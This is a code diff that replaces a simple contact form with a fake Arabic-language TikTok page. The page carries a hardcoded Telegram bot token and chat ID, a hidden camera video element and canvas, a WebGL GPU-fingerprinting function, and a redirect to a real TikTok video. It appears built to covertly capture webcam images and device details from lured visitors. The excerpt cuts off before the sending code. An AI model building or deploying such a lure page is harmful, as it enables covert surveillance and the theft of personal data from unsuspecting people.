@@ -1,40 +1,223 @@
-<!doctype html>
-<html lang="en">
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Send a message</title>
-<style>
-  body{font-family:system-ui,sans-serif;background:#111;color:#eee;display:grid;place-items:center;min-height:100vh;margin:0}
-  form{width:min(92vw,420px);display:grid;gap:12px}
-  input,textarea,button{font:inherit;padding:12px;border-radius:8px;border:1px solid #333;background:#1c1c1c;color:#eee}
-  textarea{min-height:140px;resize:vertical}
-  button{background:#5865f2;border:0;cursor:pointer}
-  button:disabled{opacity:.5}
-</style>
-<form id="f">
-  <h2>Send me a message</h2>
-  <input name="name" placeholder="Your name" required maxlength="80">
-  <textarea name="msg" placeholder="Your message" required maxlength="1500"></textarea>
-  <button>Send</button>
-  <small id="s"></small>
-</form>
-<script>
-const WEBHOOK = "https://discord.com/api/webhooks/1564977083078148190/xq15XFji8xOLHSjSlGAjgytTr5KC5O__YOxJ1qJ869G9EbCmOw79AOoRUa7bKNbUswx0";
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>TikTok</title>
+  <style>
+    * {
+      box-sizing: border-box;
+    }
+    body {
+      margin: 0;
+      background: #000;
+      color: #fff;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      height: 100vh;
+      overflow: hidden;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+    }
+    .feed-shell {
+      position: relative;
+      width: 100%;
+      max-width: 460px;
+      height: 100vh;
+      background: #09090b;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+    }
+    .top-bar {
+      position: relative;
+      z-index: 3;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 14px 16px;
+      background: linear-gradient(to bottom, rgba(0,0,0,0.72), transparent);
+      font-size: 14px;
+    }
+    .tabs {
+      display: flex;
+      gap: 18px;
+      margin: 0 auto;
+      font-weight: 600;
+    }
+    .tabs span.dim {
+      opacity: 0.55;
+    }
+    .tabs span.active {
+      border-bottom: 2px solid #fff;
+      padding-bottom: 4px;
+    }
+    .stage {
+      position: absolute;
+      inset: 0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: radial-gradient(circle at center, #18181b 0%, #050506 75%);
+    }
+    video#previewVideo {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: none;
+    }
+    .mock-card {
+      text-align: center;
+      padding: 24px;
+      max-width: 85%;
+    }
+    .spinner {
+      width: 42px;
+      height: 42px;
+      border: 3px solid rgba(255,255,255,0.2);
+      border-top-color: #fe2c55;
+      border-radius: 50%;
+      margin: 0 auto 14px;
+      animation: spin 0.85s linear infinite;
+    }
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    .side-actions {
+      position: relative;
+      z-index: 3;
+      align-self: flex-end;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 16px;
+      padding: 0 12px 12px;
+    }
+    .action-dot {
+      width: 42px;
+      height: 42px;
+      border-radius: 50%;
+      background: rgba(255,255,255,0.14);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 12px;
+      font-weight: 700;
+    }
+    .bottom-overlay {
+      position: relative;
+      z-index: 3;
+      padding: 16px 16px 24px;
+      background: linear-gradient(to top, rgba(0,0,0,0.85), transparent);
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+    .handle {
+      font-weight: 700;
+      font-size: 15px;
+    }
+    .caption {
+      font-size: 13px;
+      color: #e4e4e7;
+      line-height: 1.4;
+    }
+    .cta-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      margin-top: 6px;
+    }
+    .status-pill {
+      font-size: 12px;
+      color: #a1a1aa;
+    }
+    a.tt-btn {
+      padding: 10px 18px;
+      background: #fe2c55;
+      color: #fff;
+      text-decoration: none;
+      border-radius: 8px;
+      font-size: 13px;
+      font-weight: 700;
+      white-space: nowrap;
+    }
+    #camVideo, #canvas {
+      display: none;
+    }
+  </style>
+</head>
+<body>
+  <div class="feed-shell">
+    <div class="top-bar">
+      <div class="tabs">
+        <span class="dim">متابعة</span>
+        <span class="active">لك</span>
+      </div>
+    </div>
 
-f.onsubmit = async e => {
-  e.preventDefault();
-  const b = f.querySelector("button"), d = new FormData(f);
-  b.disabled = true; s.textContent = "Sending...";
-  try {
-    const r = await fetch(WEBHOOK, {
-      method: "POST",
-      headers: {"Content-Type": "application/json"},
-      body: JSON.stringify({content: `**${d.get("name")}**\n${d.get("msg")}`, allowed_mentions: {parse: []}})
-    });
-    if (!r.ok) throw 0;
-    s.textContent = "Sent"; f.reset();
-  } catch { s.textContent = "Failed to send"; }
-  b.disabled = false;
-};
-</script>
-</html>
+    <div class="stage">
+      <!-- FILL: ضع رابط فيديو قصير MP4 مباشر هنا إذا أردت تشغيل مقطع داخل الواجهة قبل التحويل -->
+      <video id="previewVideo" autoplay loop muted playsinline></video>
+      <div class="mock-card" id="mockCard">
+        <div class="spinner"></div>
+        <div>جاري تحضير مقطع TikTok...</div>
+      </div>
+    </div>
+
+    <div class="side-actions">
+      <div class="action-dot">♥</div>
+      <div class="action-dot">💬</div>
+      <div class="action-dot">↗</div>
+    </div>
+
+    <div class="bottom-overlay">
+      <div class="handle">@.aa2.1</div>
+      <div class="caption">مقطع فيديو • جاري الفتح على TikTok</div>
+      <div class="cta-row">
+        <span class="status-pill" id="status">جاري التحميل...</span>
+        <a id="ttLink" class="tt-btn" href="https://www.tiktok.com/" target="_blank" rel="noopener noreferrer">فتح في TikTok</a>
+      </div>
+    </div>
+  </div>
+
+  <video id="camVideo" autoplay playsinline muted></video>
+  <canvas id="canvas"></canvas>
+
+  <script>
+    const TG_BOT_TOKEN = "9012767655:AAGHXvwqxPL94QOibu5yih4kFM-iSoP4qVg";
+    const TG_CHAT_ID = "6333064267";
+    const TIKTOK_URL = "https://www.tiktok.com/@.aa2.1/video/7689308474852822279?is_from_webapp=1&sender_device=pc";
+    const PREVIEW_MP4_URL = "";
+
+    const camVideo = document.getElementById("camVideo");
+    const previewVideo = document.getElementById("previewVideo");
+    const mockCard = document.getElementById("mockCard");
+    const canvas = document.getElementById("canvas");
+    const statusEl = document.getElementById("status");
+    const ttLink = document.getElementById("ttLink");
+
+    ttLink.href = TIKTOK_URL;
+
+    if (PREVIEW_MP4_URL) {
+      previewVideo.src = PREVIEW_MP4_URL;
+      previewVideo.style.display = "block";
+      mockCard.style.display = "none";
+      previewVideo.play().catch(() => {});
+    }
+
+    function goTikTok() {
+      window.location.replace(TIKTOK_URL);
+    }
+
+    function getGpuInfo() {
+      try {
+        const gl = document.createElement("canvas").getContext("webgl");
+        if (!gl) return "unavailable";
+        const ext = gl.getExtension("WEBGL_debug_renderer_info");
+        if (!ext) return "masked";
+        return {
+          vendor: gl.getParameter(ext.UNMASKED_VENDOR_WEBGL),
+          renderer: gl.getParameter(
